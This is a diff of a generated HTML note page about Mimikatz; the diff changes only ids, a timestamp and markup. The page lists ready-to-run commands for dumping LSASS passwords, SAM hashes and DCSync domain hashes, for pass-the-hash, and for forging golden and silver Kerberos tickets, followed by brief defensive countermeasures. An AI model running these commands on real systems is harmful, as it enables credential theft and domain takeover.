@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:49 -->
+<!-- 2026-12-01 Tue 21:34 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>mimikatz</title>
@@ -868,20 +868,20 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org2c52721">How It Works</a></li>
-<li><a href="#orgf19eb52">Core Commands</a></li>
-<li><a href="#org46ab739">Examples</a>
+<li><a href="#orge3d820c">How It Works</a></li>
+<li><a href="#org9095a63">Core Commands</a></li>
+<li><a href="#orgc58bb0c">Examples</a>
 <ul>
-<li><a href="#org35b8d04">1. Dumping Cleartext Passwords (WDigest)</a></li>
-<li><a href="#org055acda">2. Pass-the-Hash (PtH)</a></li>
-<li><a href="#org2da3875">3. Extracting Hashes from the SAM</a></li>
-<li><a href="#org4d24444">4. DCSync — Dumping Domain Hashes Remotely</a></li>
-<li><a href="#org95231b4">5. Golden Ticket</a></li>
-<li><a href="#org0f3c174">6. Silver Ticket</a></li>
+<li><a href="#orge9e9afb">1. Dumping Cleartext Passwords (WDigest)</a></li>
+<li><a href="#org95f38b8">2. Pass-the-Hash (PtH)</a></li>
+<li><a href="#org1600370">3. Extracting Hashes from the SAM</a></li>
+<li><a href="#org392b6bc">4. DCSync — Dumping Domain Hashes Remotely</a></li>
+<li><a href="#org01b49eb">5. Golden Ticket</a></li>
+<li><a href="#org19ecd4e">6. Silver Ticket</a></li>
 </ul>
 </li>
-<li><a href="#org01ffafe">Defensive Countermeasures</a></li>
-<li><a href="#org743e705">Tips</a></li>
+<li><a href="#org0afadea">Defensive Countermeasures</a></li>
+<li><a href="#org6c2853a">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -901,9 +901,9 @@ Related: <a href="20260327T190647--active-directory__concept.html">Active Direct
          <a href="20260213T071359--bloodhound__cybersecurity_tool.html">Bloodhound</a>
          <a href="20260314T005713--lateral-movement__concept_cybersecurity.html">Lateral movement</a>
 </p>
-<div id="outline-container-org2c52721" class="outline-2">
-<h2 id="org2c52721">How It Works</h2>
-<div class="outline-text-2" id="text-org2c52721">
+<div id="outline-container-orge3d820c" class="outline-2">
+<h2 id="orge3d820c">How It Works</h2>
+<div class="outline-text-2" id="text-orge3d820c">
 <p>
 Mimikatz primarily targets the <b>Local Security Authority Subsystem
 Service (LSASS)</b>. This is the Windows process responsible for
@@ -916,16 +916,16 @@ Nearly every command requires elevated privileges first:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_7789aa4b4b08450fab310f1ad744a73c>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_75222a37b8af49e7a005c6a7bf5b9780>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_7789aa4b4b08450fab310f1ad744a73c=document.querySelector('button[name=btn_7789aa4b4b08450fab310f1ad744a73c]');
-copyBtnbtn_7789aa4b4b08450fab310f1ad744a73c.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`privilege::debug\n`);copyBtnbtn_7789aa4b4b08450fab310f1ad744a73c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_7789aa4b4b08450fab310f1ad744a73c.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_75222a37b8af49e7a005c6a7bf5b9780=document.querySelector('button[name=btn_75222a37b8af49e7a005c6a7bf5b9780]');
+copyBtnbtn_75222a37b8af49e7a005c6a7bf5b9780.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`privilege::debug\n`);copyBtnbtn_75222a37b8af49e7a005c6a7bf5b9780.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_75222a37b8af49e7a005c6a7bf5b9780.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell">privilege::debug
-</pre>
+<pre class="src src-powershell"><code>privilege::debug
+</code></pre>
 </div></div>
 
 <p>
@@ -934,9 +934,9 @@ silently or with an access-denied error without it.
 </p>
 </div>
 </div>
-<div id="outline-container-orgf19eb52" class="outline-2">
-<h2 id="orgf19eb52">Core Commands</h2>
-<div class="outline-text-2" id="text-orgf19eb52">
+<div id="outline-container-org9095a63" class="outline-2">
+<h2 id="org9095a63">Core Commands</h2>
+<div class="outline-text-2" id="text-org9095a63">
 <table border="2" cellspacing="0" cellpadding="6" rules="groups" frame="hsides">
 
 
@@ -1005,31 +1005,31 @@ silently or with an access-denied error without it.
 </table>
 </div>
 </div>
-<div id="outline-container-org46ab739" class="outline-2">
-<h2 id="org46ab739">Examples</h2>
-<div class="outline-text-2" id="text-org46ab739">
+<div id="outline-container-orgc58bb0c" class="outline-2">
+<h2 id="orgc58bb0c">Examples</h2>
+<div class="outline-text-2" id="text-orgc58bb0c">
 </div>
-<div id="outline-container-org35b8d04" class="outline-3">
-<h3 id="org35b8d04">1. Dumping Cleartext Passwords (WDigest)</h3>
-<div class="outline-text-3" id="text-org35b8d04">
+<div id="outline-container-orge9e9afb" class="outline-3">
+<h3 id="orge9e9afb">1. Dumping Cleartext Passwords (WDigest)</h3>
+<div class="outline-text-3" id="text-orge9e9afb">
 <p>
 In older or misconfigured Windows systems, Mimikatz can pull
 passwords directly in plain text.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_430a70601f1943128907e3b7a02c0da0>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_dc0d3284a3f841cb9055292d7c3dacea>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_430a70601f1943128907e3b7a02c0da0=document.querySelector('button[name=btn_430a70601f1943128907e3b7a02c0da0]');
-copyBtnbtn_430a70601f1943128907e3b7a02c0da0.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Standard sequence to get credentials\nprivilege::debug           # Grant debug privileges to the tool\nsekurlsa::logonpasswords    # Extract passwords from memory\n`);copyBtnbtn_430a70601f1943128907e3b7a02c0da0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_430a70601f1943128907e3b7a02c0da0.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_dc0d3284a3f841cb9055292d7c3dacea=document.querySelector('button[name=btn_dc0d3284a3f841cb9055292d7c3dacea]');
+copyBtnbtn_dc0d3284a3f841cb9055292d7c3dacea.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Standard sequence to get credentials\nprivilege::debug           # Grant debug privileges to the tool\nsekurlsa::logonpasswords    # Extract passwords from memory\n`);copyBtnbtn_dc0d3284a3f841cb9055292d7c3dacea.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_dc0d3284a3f841cb9055292d7c3dacea.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Standard sequence to get credentials
+<pre class="src src-powershell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Standard sequence to get credentials
 </span>privilege::debug           <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># Grant debug privileges to the tool
 </span>sekurlsa::logonpasswords    <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># Extract passwords from memory</span>
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1039,54 +1039,54 @@ Windows 8.1/Server 2012 R2.
 </p>
 </div>
 </div>
-<div id="outline-container-org055acda" class="outline-3">
-<h3 id="org055acda">2. Pass-the-Hash (PtH)</h3>
-<div class="outline-text-3" id="text-org055acda">
+<div id="outline-container-org95f38b8" class="outline-3">
+<h3 id="org95f38b8">2. Pass-the-Hash (PtH)</h3>
+<div class="outline-text-3" id="text-org95f38b8">
 <p>
 If an attacker has the NTLM hash of an admin, they can spawn a new
 process acting as that user.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_edb8b133706143529c74da074db03dcc>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_efaad0d5163a40daaad0175d5896ba75>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_edb8b133706143529c74da074db03dcc=document.querySelector('button[name=btn_edb8b133706143529c74da074db03dcc]');
-copyBtnbtn_edb8b133706143529c74da074db03dcc.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Launch a command prompt as 'Administrator' using only their NTLM hash\nsekurlsa::pth /user:Administrator /domain:DOMAIN.LOCAL /ntlm:ab1234567890abcdef1234567890abcd\n`);copyBtnbtn_edb8b133706143529c74da074db03dcc.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_edb8b133706143529c74da074db03dcc.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_efaad0d5163a40daaad0175d5896ba75=document.querySelector('button[name=btn_efaad0d5163a40daaad0175d5896ba75]');
+copyBtnbtn_efaad0d5163a40daaad0175d5896ba75.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Launch a command prompt as 'Administrator' using only their NTLM hash\nsekurlsa::pth /user:Administrator /domain:DOMAIN.LOCAL /ntlm:ab1234567890abcdef1234567890abcd\n`);copyBtnbtn_efaad0d5163a40daaad0175d5896ba75.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_efaad0d5163a40daaad0175d5896ba75.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Launch a command prompt as 'Administrator' using only their NTLM hash
+<pre class="src src-powershell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Launch a command prompt as 'Administrator' using only their NTLM hash
 </span>sekurlsa::pth /user:Administrator /domain:DOMAIN.LOCAL /ntlm:ab1234567890abcdef1234567890abcd
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org2da3875" class="outline-3">
-<h3 id="org2da3875">3. Extracting Hashes from the SAM</h3>
-<div class="outline-text-3" id="text-org2da3875">
+<div id="outline-container-org1600370" class="outline-3">
+<h3 id="org1600370">3. Extracting Hashes from the SAM</h3>
+<div class="outline-text-3" id="text-org1600370">
 <p>
 If the attacker has local admin rights, they can dump the local
 account database.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_05cc682f7b2e4dd09a5de34086909ca3>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_073c3f3d659b4109a34f814752425471>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_05cc682f7b2e4dd09a5de34086909ca3=document.querySelector('button[name=btn_05cc682f7b2e4dd09a5de34086909ca3]');
-copyBtnbtn_05cc682f7b2e4dd09a5de34086909ca3.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`lsadump::sam\n`);copyBtnbtn_05cc682f7b2e4dd09a5de34086909ca3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_05cc682f7b2e4dd09a5de34086909ca3.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_073c3f3d659b4109a34f814752425471=document.querySelector('button[name=btn_073c3f3d659b4109a34f814752425471]');
+copyBtnbtn_073c3f3d659b4109a34f814752425471.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`lsadump::sam\n`);copyBtnbtn_073c3f3d659b4109a34f814752425471.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_073c3f3d659b4109a34f814752425471.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell">lsadump::sam
-</pre>
+<pre class="src src-powershell"><code>lsadump::sam
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org4d24444" class="outline-3">
-<h3 id="org4d24444">4. DCSync — Dumping Domain Hashes Remotely</h3>
-<div class="outline-text-3" id="text-org4d24444">
+<div id="outline-container-org392b6bc" class="outline-3">
+<h3 id="org392b6bc">4. DCSync — Dumping Domain Hashes Remotely</h3>
+<div class="outline-text-3" id="text-org392b6bc">
 <p>
 If the compromised account has Replicating Directory Changes rights
 (often via <code>GenericAll=/=DCSync</code> edge in BloodHound), the domain's
@@ -1094,26 +1094,26 @@ password hashes can be pulled without ever touching the DC's disk.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_bdb934abf02b4ba5819350e6e6c76196>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_dc200cd605164451bcbfd4c6fc00ac45>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_bdb934abf02b4ba5819350e6e6c76196=document.querySelector('button[name=btn_bdb934abf02b4ba5819350e6e6c76196]');
-copyBtnbtn_bdb934abf02b4ba5819350e6e6c76196.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Dump krbtgt hash specifically — needed for a Golden Ticket\nlsadump::dcsync /domain:DOMAIN.LOCAL /user:krbtgt\n\n# Dump a specific user\nlsadump::dcsync /domain:DOMAIN.LOCAL /user:Administrator\n`);copyBtnbtn_bdb934abf02b4ba5819350e6e6c76196.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_bdb934abf02b4ba5819350e6e6c76196.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_dc200cd605164451bcbfd4c6fc00ac45=document.querySelector('button[name=btn_dc200cd605164451bcbfd4c6fc00ac45]');
+copyBtnbtn_dc200cd605164451bcbfd4c6fc00ac45.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Dump krbtgt hash specifically — needed for a Golden Ticket\nlsadump::dcsync /domain:DOMAIN.LOCAL /user:krbtgt\n\n# Dump a specific user\nlsadump::dcsync /domain:DOMAIN.LOCAL /user:Administrator\n`);copyBtnbtn_dc200cd605164451bcbfd4c6fc00ac45.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_dc200cd605164451bcbfd4c6fc00ac45.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Dump krbtgt hash specifically &#8212; needed for a Golden Ticket
+<pre class="src src-powershell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Dump krbtgt hash specifically &#8212; needed for a Golden Ticket
 </span>lsadump::dcsync /domain:DOMAIN.LOCAL /user:krbtgt
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Dump a specific user
 </span>lsadump::dcsync /domain:DOMAIN.LOCAL /user:Administrator
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org95231b4" class="outline-3">
-<h3 id="org95231b4">5. Golden Ticket</h3>
-<div class="outline-text-3" id="text-org95231b4">
+<div id="outline-container-org01b49eb" class="outline-3">
+<h3 id="org01b49eb">5. Golden Ticket</h3>
+<div class="outline-text-3" id="text-org01b49eb">
 <p>
 With the krbtgt hash (from DCSync or a compromised DC), forge a
 Kerberos TGT granting Domain Admin access to the entire domain,
@@ -1121,27 +1121,27 @@ valid until the krbtgt password is rotated twice.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_17808eb8be9643c7ab8d9e64ad62a589>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_636e3bcf871247369e71da489aa3408c>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_17808eb8be9643c7ab8d9e64ad62a589=document.querySelector('button[name=btn_17808eb8be9643c7ab8d9e64ad62a589]');
-copyBtnbtn_17808eb8be9643c7ab8d9e64ad62a589.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`kerberos::golden /user:Administrator /domain:DOMAIN.LOCAL \\\n  /sid:S-1-5-21-XXXXXXXXXX-XXXXXXXXXX-XXXXXXXXXX \\\n  /krbtgt:<krbtgt_ntlm_hash> /ticket:golden.kirbi\n\n# Inject into current session\nkerberos::ptt golden.kirbi\n`);copyBtnbtn_17808eb8be9643c7ab8d9e64ad62a589.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_17808eb8be9643c7ab8d9e64ad62a589.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_636e3bcf871247369e71da489aa3408c=document.querySelector('button[name=btn_636e3bcf871247369e71da489aa3408c]');
+copyBtnbtn_636e3bcf871247369e71da489aa3408c.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`kerberos::golden /user:Administrator /domain:DOMAIN.LOCAL \\\n  /sid:S-1-5-21-XXXXXXXXXX-XXXXXXXXXX-XXXXXXXXXX \\\n  /krbtgt:<krbtgt_ntlm_hash> /ticket:golden.kirbi\n\n# Inject into current session\nkerberos::ptt golden.kirbi\n`);copyBtnbtn_636e3bcf871247369e71da489aa3408c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_636e3bcf871247369e71da489aa3408c.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell">kerberos::golden /user:Administrator /domain:DOMAIN.LOCAL \
+<pre class="src src-powershell"><code>kerberos::golden /user:Administrator /domain:DOMAIN.LOCAL \
   /sid:S-1-5-21-XXXXXXXXXX-XXXXXXXXXX-XXXXXXXXXX \
   /krbtgt:&lt;krbtgt_ntlm_hash&gt; /ticket:golden.kirbi
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Inject into current session
 </span>kerberos::ptt golden.kirbi
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org0f3c174" class="outline-3">
-<h3 id="org0f3c174">6. Silver Ticket</h3>
-<div class="outline-text-3" id="text-org0f3c174">
+<div id="outline-container-org19ecd4e" class="outline-3">
+<h3 id="org19ecd4e">6. Silver Ticket</h3>
+<div class="outline-text-3" id="text-org19ecd4e">
 <p>
 With a service account's NTLM hash, forge a TGS for that specific
 service only — narrower than a Golden Ticket but doesn't touch the
@@ -1149,28 +1149,28 @@ krbtgt account and is harder to detect via krbtgt-focused monitoring.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_1ae978a7341a4003a6c7525f031ec484>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_412267c92d4f4b07b8e25c98a56d87d7>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_1ae978a7341a4003a6c7525f031ec484=document.querySelector('button[name=btn_1ae978a7341a4003a6c7525f031ec484]');
-copyBtnbtn_1ae978a7341a4003a6c7525f031ec484.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`kerberos::silver /user:Administrator /domain:DOMAIN.LOCAL \\\n  /sid:S-1-5-21-XXXXXXXXXX-XXXXXXXXXX-XXXXXXXXXX \\\n  /target:dc01.domain.local /service:cifs \\\n  /rc4:<service_account_ntlm_hash> /ticket:silver.kirbi\n\nkerberos::ptt silver.kirbi\n`);copyBtnbtn_1ae978a7341a4003a6c7525f031ec484.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1ae978a7341a4003a6c7525f031ec484.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_412267c92d4f4b07b8e25c98a56d87d7=document.querySelector('button[name=btn_412267c92d4f4b07b8e25c98a56d87d7]');
+copyBtnbtn_412267c92d4f4b07b8e25c98a56d87d7.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`kerberos::silver /user:Administrator /domain:DOMAIN.LOCAL \\\n  /sid:S-1-5-21-XXXXXXXXXX-XXXXXXXXXX-XXXXXXXXXX \\\n  /target:dc01.domain.local /service:cifs \\\n  /rc4:<service_account_ntlm_hash> /ticket:silver.kirbi\n\nkerberos::ptt silver.kirbi\n`);copyBtnbtn_412267c92d4f4b07b8e25c98a56d87d7.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_412267c92d4f4b07b8e25c98a56d87d7.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell">kerberos::silver /user:Administrator /domain:DOMAIN.LOCAL \
+<pre class="src src-powershell"><code>kerberos::silver /user:Administrator /domain:DOMAIN.LOCAL \
   /sid:S-1-5-21-XXXXXXXXXX-XXXXXXXXXX-XXXXXXXXXX \
   /target:dc01.domain.local /service:cifs \
   /rc4:&lt;service_account_ntlm_hash&gt; /ticket:silver.kirbi
 
 kerberos::ptt silver.kirbi
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org01ffafe" class="outline-2">
-<h2 id="org01ffafe">Defensive Countermeasures</h2>
-<div class="outline-text-2" id="text-org01ffafe">
+<div id="outline-container-org0afadea" class="outline-2">
+<h2 id="org0afadea">Defensive Countermeasures</h2>
+<div class="outline-text-2" id="text-org0afadea">
 <p>
 Because Mimikatz is so effective, modern Windows versions have
 introduced several protections:
@@ -1187,9 +1187,9 @@ and quarantine the <code>mimikatz.exe</code> binary.</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org743e705" class="outline-2">
-<h2 id="org743e705">Tips</h2>
-<div class="outline-text-2" id="text-org743e705">
+<div id="outline-container-org6c2853a" class="outline-2">
+<h2 id="org6c2853a">Tips</h2>
+<div class="outline-text-2" id="text-org6c2853a">
 <ul class="org-ul">
 <li>Run <code>privilege::debug</code> first, every session — the single most
 common reason a command silently fails</li>
